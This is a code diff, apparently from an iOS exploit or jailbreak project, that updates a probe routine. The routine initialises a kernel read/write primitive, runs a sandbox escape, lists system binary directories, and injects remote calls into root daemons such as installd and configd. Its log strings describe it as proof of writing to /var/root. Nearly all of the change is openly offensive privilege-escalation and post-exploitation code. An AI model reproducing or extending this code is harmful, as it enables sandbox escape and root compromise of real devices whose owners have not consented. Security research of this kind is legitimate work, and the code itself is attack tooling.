@@ -475,14 +475,36 @@ static void* P1mWorker(void* arg) {
 }
 
 
+#import <dirent.h>
+extern BOOL krw_duo_custom_probe_for_name(const char* name, krw_log_block_t logger, NSError** error);
+
+static void P1z16ListDir(const char* path, int maxNames) {
+    DIR* d = opendir(path);
+    if (!d) {
+        TXMP1_LOG(@"DIRLIST %s FAIL errno=%d", path, errno);
+        return;
+    }
+    NSMutableString* names = [NSMutableString string];
+    struct dirent* ent = NULL;
+    int n = 0;
+    while ((ent = readdir(d)) != NULL && n < maxNames) {
+        if (ent->d_name[0] == '.') continue;
+        if (n) [names appendString:@","];
+        [names appendFormat:@"%s", ent->d_name];
+        n++;
+    }
+    closedir(d);
+    TXMP1_LOG(@"DIRLIST %s OK n=%d: %@", path, n, names);
+}
+
 void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
     void (^finish)(BOOL) = [completion copy];
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
       signal(SIGPIPE, SIG_IGN);
       NSString* docsDir = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z15.log"];
+      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z16.log"];
       gTraceFd = open([tracePath UTF8String], O_WRONLY | O_CREAT | O_TRUNC, 0644);
-      TXMP1_LOG(@"TXMP1 PROBE START v1z15 (SBX escape v2 full token strings + FS proof)");
+      TXMP1_LOG(@"TXMP1 PROBE START v1z16 (root daemon RemoteCall uid + /var/root write proof + tool dirs)");
       int st = -1;
       for (int attempt = 0; attempt < 6; attempt++) {
           st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
@@ -506,16 +528,39 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
           finish(NO);
           return;
       }
-      TXMP1_LOG(@"v1z15 target layout OK; running krw_duo_sbx_escape v2");
-      NSError* rerr = nil;
-      BOOL ok = krw_duo_sbx_escape(^(NSString* line) { TXMP1_LOG(@"SBX2: %@", line); }, &rerr);
-      TXMP1_LOG(@"v1z15 krw_duo_sbx_escape ok=%d err=%@", ok ? 1 : 0, rerr ? rerr.localizedDescription : @"none");
+      NSError* sbxErr = nil;
+      BOOL sbxOk = krw_duo_sbx_escape(^(NSString* line) { TXMP1_LOG(@"SBX2: %@", line); }, &sbxErr);
+      TXMP1_LOG(@"v1z16 sbx token consume ok=%d", sbxOk ? 1 : 0);
+
+      P1z16ListDir("/usr/bin", 60);
+      P1z16ListDir("/usr/sbin", 60);
+      P1z16ListDir("/usr/libexec", 60);
+      P1z16ListDir("/sbin", 30);
+      P1z16ListDir("/bin", 30);
+      P1z16ListDir("/Developer", 20);
+      P1z16ListDir("/Developer/usr/bin", 30);
+      P1z16ListDir("/System/Developer/usr/bin", 30);
+
+      const char* daemons[] = {"installd", "powerd", "configd", "runningboardd", "notifyd", "fseventsd", "dasd"};
+      for (int i = 0; i < 7; i++) {
+          if (krw_duo_worker_io_quarantined()) {
+              TXMP1_LOG(@"QUARANTINED before %s -> stop remote calls", daemons[i]);
+              break;
+          }
+          pid_t pid = RCDemoPIDForName(daemons[i]);
+          TXMP1_LOG(@"DAEMON CHECK name=%s pid=%d", daemons[i], pid);
+          if (pid <= 0) continue;
+          NSError* rerr = nil;
+          BOOL ok = krw_duo_custom_probe_for_name(daemons[i], ^(NSString* line) { TXMP1_LOG(@"RP: %@", line); }, &rerr);
+          TXMP1_LOG(@"DAEMON RC RESULT name=%s ok=%d err=%@ quarantined=%d", daemons[i], ok ? 1 : 0, rerr ? rerr.localizedDescription : @"none", krw_duo_worker_io_quarantined() ? 1 : 0);
+      }
+
       if (krw_duo_worker_io_quarantined()) {
-          TXMP1_LOG(@"quarantined; keeping worker alive without krw_deinit");
+          TXMP1_LOG(@"quarantined; parking without krw_deinit");
           for (;;) sleep(3600);
       }
       int ds = krw_deinit();
-      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d v1z15 sbxOk=%d", ds, ok ? 1 : 0);
-      finish(ds == KRWStatusOK && ok);
+      TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d v1z16 complete", ds);
+      finish(ds == KRWStatusOK);
     });
 }
